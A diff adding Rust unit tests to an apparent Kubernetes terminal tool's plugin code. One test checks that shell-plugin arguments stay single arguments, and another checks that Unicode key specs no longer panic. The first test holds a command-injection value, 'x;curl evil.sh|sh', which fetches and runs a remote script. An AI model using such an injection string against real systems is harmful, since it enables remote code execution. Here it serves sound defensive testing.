@@ -432,6 +432,19 @@ mod tests {
     use super::*;
 
     #[test]
+    fn plugin_values_stay_single_arguments() {
+        // The README's shell example: the script is left alone, and a hostile
+        // name reaches sh as $1, one argument, never as script text.
+        let p: Plugin = serde_yaml::from_str(
+            r#"{name: logs, key: ctrl-l, scopes: [pods], command: sh, args: ["-c", 'kubectl logs "$1" -n "$2"', "sh", $NAME, $NAMESPACE]}"#,
+        )
+        .unwrap();
+        let evil = "x;curl evil.sh|sh";
+        let cmd = p.command_line(&[("NAME", evil), ("NAMESPACE", "default")]);
+        assert_eq!(cmd, ["sh", "-c", r#"kubectl logs "$1" -n "$2""#, "sh", evil, "default"]);
+    }
+
+    #[test]
     fn key_specs_with_unicode_do_not_panic() {
         // The Kelvin sign lowercases to a one-byte `k`.
         // It used to panic ("not a char boundary"); any answer will do.
